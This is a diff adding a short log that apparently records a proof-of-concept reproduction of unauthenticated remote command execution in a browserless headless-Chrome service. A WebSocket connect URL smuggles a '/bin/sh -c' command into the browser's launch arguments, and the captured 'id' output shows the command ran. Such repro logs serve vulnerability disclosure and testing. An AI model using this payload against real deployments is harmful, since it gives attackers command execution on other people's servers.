@@ -1,0 +1,6 @@
+configured TOKEN=browserless-secret (no token sent on WebSocket)
+connect=ws://127.0.0.1:41727/devtools/page/BLESS_REPRO_1797581675004?launch=%7B%22args%22%3A%5B%22--utility-cmd-prefix%3D%2Fbin%2Fsh%20-c%20id%3E%2Ftmp%2Fbrowserless-page-rce-z9Zg4T%2Frce-output.txt%22%5D%7D
+upgrade=101 Switching Protocols
+cdp={"id":1,"result":{"result":{"type":"number","value":2,"description":"2"}}}
+marker exists=true
+marker=uid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)
